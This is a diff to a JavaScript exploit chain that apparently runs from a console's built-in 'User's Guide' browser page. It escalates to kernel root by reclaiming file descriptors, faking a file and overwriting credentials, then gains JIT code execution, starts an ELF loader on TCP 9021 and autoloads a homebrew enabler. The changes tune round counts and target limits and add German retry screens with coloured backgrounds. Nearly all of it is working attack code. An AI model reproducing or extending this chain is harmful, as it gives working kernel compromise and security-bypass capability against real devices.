@@ -49,7 +49,7 @@
 // f_data to testAlias, GPU-writes page24, fchown(hit+40,0x11223344,0x55667788), reads via
 // hit+39 expecting 0x11223344. If testOk, phase write does actual flags via dmapAlias;
 // then verify static S slots, restore tableB/root checks, cleanup. Rounds72.
-const P1410_ROUNDS = 280;
+const P1410_ROUNDS = 320;
 globalThis.POC_ROUNDS = P1410_ROUNDS;
 
 const P1410_MAGIC = 0x1122334455667788n;
@@ -187,6 +187,13 @@ function p1410Banner(step, text) {
 }
 function p1410Ui(text) {
   try { if (typeof poc_screen === 'function') poc_screen('>>> ' + text); } catch (e) {}
+}
+function p1410Retry(reason) {
+  try { p1410Banner('RETRY', '*** ' + reason + ' ***\n>>> User\'s Guide mit CIRCLE komplett schliessen, kurz warten, dann mit CROSS neu oeffnen.'); } catch (e) {}
+  try { document.body.style.background = '#3b1118'; const c = document.getElementById('console'); if (c) c.style.background = '#3b1118'; } catch (e) {}
+}
+function p1410OkBg() {
+  try { document.body.style.background = '#0c2419'; const c = document.getElementById('console'); if (c) c.style.background = '#0c2419'; } catch (e) {}
 }
 
 // Optional Tester-mode handoff (same as probe757): the Tester server injects
@@ -860,7 +867,7 @@ function poc_run() {
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
   }
-  if (R >= 17 && R <= 64) {
+  if (R >= 17 && R <= 80) {
     if (!q.exploitReady) return [p1410E()];
     const ti = R - 17;
     if (!q.targets || ti >= q.targets.length) return [p1410E()];
@@ -885,7 +892,7 @@ function poc_run() {
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
   }
-  if (R === 65) {
+  if (R === 81) {
     const calls = [];
     if (q.exploitReady && q.candFds && q.candFds.length) {
       for (let i = 0; i < q.candFds.length; i++) calls.push(p1410S(92, [q.candFds[i], 3, 0], 'gf' + i));
@@ -894,7 +901,7 @@ function poc_run() {
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
   }
-  if (R === 66) {
+  if (R === 82) {
     const calls = [];
     if (q.exploitReady && q.hitFd >= 0 && q.hitFd + 43 <= q.lastDup && q.readSafe && q.twentyTwo) {
       calls.push(p1410S(54, [q.hitFd + 1, 0x4004a101, q.out1], 'credLo'));
@@ -906,7 +913,7 @@ function poc_run() {
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
   }
-  if (R === 67) {
+  if (R === 83) {
     if (q.stop || q.phase !== 'root') return [p1410E()];
     const cred = q.cred;
     const np = new Uint8Array(q.p24Bytes);
@@ -952,7 +959,7 @@ function poc_run() {
     q.ridx = {}; calls.forEach((c, i) => { if (c.tag) q.ridx[c.tag] = i + 1; });
     return calls;
   }
-  if (R >= 68) {
+  if (R >= 84) {
     q.lastPhase = q.phase;
     const calls = [];
     if (q.phase === 'root2') {
@@ -1466,7 +1473,7 @@ function poc_done() {
     q.slotWant = [];
     for (let i = 0; i < P1410_RUNLEN; i++) q.slotWant.push(p1410FgetflExpected((P1410_FAKE_FLAGS & ~0xff00) | ((i & 0xff) << 8)) >>> 0);
     const targets = p1410ScanTargets(c1, 'c1', q).concat(p1410ScanTargets(c2, 'c2', q));
-    q.targets = targets.slice(0, 48);
+    q.targets = targets.slice(0, 64);
     const candSet = new Set();
     for (const tg of q.targets) for (const fd of tg.cands) candSet.add(fd);
     q.candFds = Array.from(candSet).sort((a, b) => a - b);
@@ -1539,12 +1546,13 @@ function poc_done() {
     }
     const tsum = q.targets.map(t => `${t.region}:${t.pg}:s=0x${t.s.toString(16)}:st=0x${t.start.toString(16)}:c=${t.cands.join(',')}`).join(';');
     p1410Sync('P1410E', `firstDup=${start}|lastDup=${end}|range=${start}..${end}:${cnt}:${q.closeEnabled ? 1 : 0}|c1cap8k=${c1.cap8k.join(',')}|c1cap16k=${c1.cap16k.join(',')}|c2cap8k=${c2.cap8k.join(',')}|c2cap16k=${c2.cap16k.join(',')}|tails=${q.leakCand.join(';')}|tcount=${q.targets.length}|c1info=${c1.capInfo.join(';')}|c2info=${c2.capInfo.join(';')}|c1near=${c1.nearTails.join(';')}|c2near=${c2.nearTails.join(';')}|c1z=${c1.zeroPages}|c2z=${c2.zeroPages}|c1ptrs=${c1.ptrs.join(',')}|c2ptrs=${c2.ptrs.join(',')}|c1deep=${c1.deep.join(';')}|c2deep=${c2.deep.join(';')}|c1pages=${c1.pages}|c2pages=${c2.pages}|targets=${tsum}|note=${note}|err=${err}`);
-    if (q.leakCand.length > 0) p1410Banner('3/7', 'Tail-Reclaim TREFFER: ' + q.leakCand[0] + ' | targets=' + q.targets.length); else p1410Banner('3/7', "Tail-Reclaim MISS (kein Tail gefunden) - User's Guide komplett schliessen und neu oeffnen.");
+    if (q.leakCand.length > 0) p1410Banner('3/7', 'Tail-Reclaim TREFFER: ' + q.leakCand[0] + ' | targets=' + q.targets.length);
+    else p1410Retry('Tail-Reclaim MISS - kein Tail gefunden.');
     return false;
   }
   if (R === 16) return false;
-  if (R >= 17 && R <= 64) return false;
-  if (R === 65) {
+  if (R >= 17 && R <= 80) return false;
+  if (R === 81) {
     const err = p1410ReadErrno(v, q);
     const vals = []; let hit = -1, hitSlot = -1;
     for (let i = 0; i < q.candFds.length; i++) {
@@ -1559,11 +1567,11 @@ function poc_done() {
     q.hitFd = hit; q.hitSlot = hitSlot;
     p1410Sync('P1410F', `ready=${q.exploitReady ? 1 : 0}|p24=${q.p24pg}|tail=${q.p24FromC2?'c2':'c1'}|slot=${hitSlot}|ncand=${q.candFds.length}|hit=${hit}|ok=${hit >= 0 ? 1 : 0}|vals=${vals.join(',')}|err=${err}`);
     if (hit >= 0) p1410Banner('4/7', 'Fake-File HIT: fd=' + hit + ' (Slot ' + hitSlot + ') - Root wird vorbereitet.');
-    else if (!q.exploitReady) p1410Banner('4/7', "FEHLGESCHLAGEN: kein Tail/Kandidat - User's Guide schliessen und neu oeffnen.");
-    else p1410Banner('4/7', "Kandidat verfehlt (hit=-1) - User's Guide schliessen und neu oeffnen.");
+    else if (!q.exploitReady) p1410Retry('FEHLGESCHLAGEN: kein Tail/Kandidat gefunden.');
+    else p1410Retry('Kandidat verfehlt (hit=-1) - kein Fake-File-Hit.');
     return false;
   }
-  if (R === 66) {
+  if (R === 82) {
     const err = p1410ReadErrno(v, q);
     let lo = -1, hi = -1;
     try { const b = read_memory(q.out1, 4, 'P1410CLO'); lo = p1410U32(b, 0); } catch (e) {}
@@ -1573,7 +1581,7 @@ function poc_done() {
     q.cred = cred;
     q.credOk = (lo >= 0 && hi >= 0 && cred >= 0xffff800000000000n && cred < 0xffffffffffffffffn);
     p1410Sync('P1410G', `ready=${q.exploitReady ? 1 : 0}|readSafe=${q.readSafe ? 1 : 0}|hit=${q.hitFd}|twentyTwo=${q.twentyTwo ? 1 : 0}|origFp=0x${q.realFp.toString(16)}|credLo=0x${(lo >>> 0).toString(16)}|credHi=0x${(hi >>> 0).toString(16)}|cred=0x${cred.toString(16)}|credOk=${q.credOk ? 1 : 0}|getflAfter=${gotFl}|want=${q.wantFake}|err=${err}`);
-    if (q.hitFd >= 0 && q.credOk) p1410Banner('5/7', 'Root erreicht (cred=0x' + q.cred.toString(16) + ') - bereite Elfldr/JIT vor ...'); else p1410Banner('5/7', 'Root nicht erreicht - Exploit fehlgeschlagen.');
+    if (q.hitFd >= 0 && q.credOk) p1410Banner('5/7', 'Root erreicht (cred=0x' + q.cred.toString(16) + ') - bereite Elfldr/JIT vor ...'); else p1410Retry('Root nicht erreicht - Exploit fehlgeschlagen.');
     let pre = [];
     try { const b = read_memory(q.drOut, 56, 'P1410ST'); for (let i = 0; i < 14; i++) pre.push(p1410U32(b, i * 4) >>> 0); } catch (e) { pre = new Array(14).fill(0xffffffff); }
     const mk64 = (a, b) => (BigInt(a >>> 0) | (BigInt(b >>> 0) << 32n));
@@ -1600,7 +1608,7 @@ function poc_done() {
     p1410Sync('P1410L', `pid=${q.pid}|mask=${h64(mask)}|hash=${h64(phash)}|d1=${d1}|d2=${d2}|dmap=${h64(dm)}|bucket=${h64(bucket)}|preSf=${h64(preSf)}|preT=${h64(preT)}|preQa=${h64(preQa)}|preUt=${h64(preUt)}|newSf=${h64(newSf)}|newT=${h64(newT)}|newQa=${h64(newQa)}|newUt=${h64(newUt)}|staticOk=${staticOK ? 1 : 0}|phase=${q.phase}|err=${err}`);
     return false;
   }
-  if (R === 67) {
+  if (R === 83) {
     if (q.phase !== 'root') { p1410Sync('P1410H', `skip=1|phase=${q.phase}`); return false; }
     const err = p1410ReadErrno(v, q);
     let uidV = -1, ruidV = -1, svuidV = -1, refV = -1, gidV = -1;
@@ -1626,7 +1634,7 @@ function poc_done() {
     p1410Sync('P1410H', `step=prep|cred=0x${q.cred.toString(16)}|uidV=${uidV}|ruidV=${ruidV}|svuidV=${svuidV}|refV=${refV}|gidV=${gidV}|crossVal=0x${(crossVal >>> 0).toString(16)}|capsLo=0x${(capsLo >>> 0).toString(16)}|capsHi=0x${(capsHi >>> 0).toString(16)}|preCred=0x${(preCred >>> 0).toString(16)}|cross67=0x${(cross67 >>> 0).toString(16)}|svuid48=${svuid48}|seteuid48=${seteuid48}|uidA=${uidA}|euidA=${euidA}|prepOk=${q.rootPrepOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
     return false;
   }
-  if (R >= 68) {
+  if (R >= 84) {
     const ph = q.lastPhase;
     if (ph === 'root2') {
       const err = p1410ReadErrno(v, q);
@@ -2129,7 +2137,7 @@ function poc_done() {
         q.jxOk = q.jxImageOk && q.jxEntryOk;
         toVerify();
         p1410Sync('P1410JX', `step=entry|eax=0x${(eax >>> 0).toString(16)}|ret=0x${raw64.toString(16)}|outRaw=0x${outU.toString(16)}|out=${outS}|entryOk=${q.jxEntryOk ? 1 : 0}|imageOk=${q.jxImageOk ? 1 : 0}|CODEEXEC=${q.jxOk ? 1 : 0}|phase=${q.phase}|err=${err}`);
-        if (q.jxEntryOk) p1410Banner('6/7', 'Elfldr Entry OK - TCP 9021 bereit, HEN-Uebergabe ...'); else p1410Banner('6/7', 'Elfldr Entry fehlgeschlagen.');
+        if (q.jxEntryOk) p1410Banner('6/7', 'Elfldr Entry OK - TCP 9021 bereit, HEN-Uebergabe ...'); else p1410Retry('Elfldr Entry fehlgeschlagen.');
         if (q.exploitReady && q.rootOk && q.jxOk) {
           try { p1410HenAutoload(); } catch (e) {}
         }
@@ -2478,7 +2486,7 @@ function poc_done() {
       if ((R === P1410_ROUNDS - 1 || (cleanupDone && earlyOk)) && !q.finishEmitted) {
         q.finishEmitted = true;
         p1410Sync('P1410$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|jxEax=0x${(q.jxEax >>> 0).toString(16)}|elfOk=${q.elfOk ? 1 : 0}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|phase=${q.phase}|err=${err}`);
-        if (q.exploitReady && q.dbgRootFinal && q.jxOk) p1410Banner('7/7', "ERFOLG - Exploit abgeschlossen. HEN wird geladen ... (User's Guide offen lassen)"); else p1410Banner('7/7', "FEHLGESCHLAGEN - User's Guide komplett schliessen und neu oeffnen.");
+        if (q.exploitReady && q.dbgRootFinal && q.jxOk) { p1410Banner('7/7', "ERFOLG - Exploit abgeschlossen. HEN wird geladen ... (User's Guide offen lassen)"); p1410OkBg(); } else p1410Retry('Exploit fehlgeschlagen.');
         // 2026-12-20: allow the Tester-server HEN autoload when root + elfldr
         // entry succeeded even if the legacy S-page verify read matches 0
         // (14.10 verifyOk=0 / err=22 is the known alias-read mismatch; the HEN
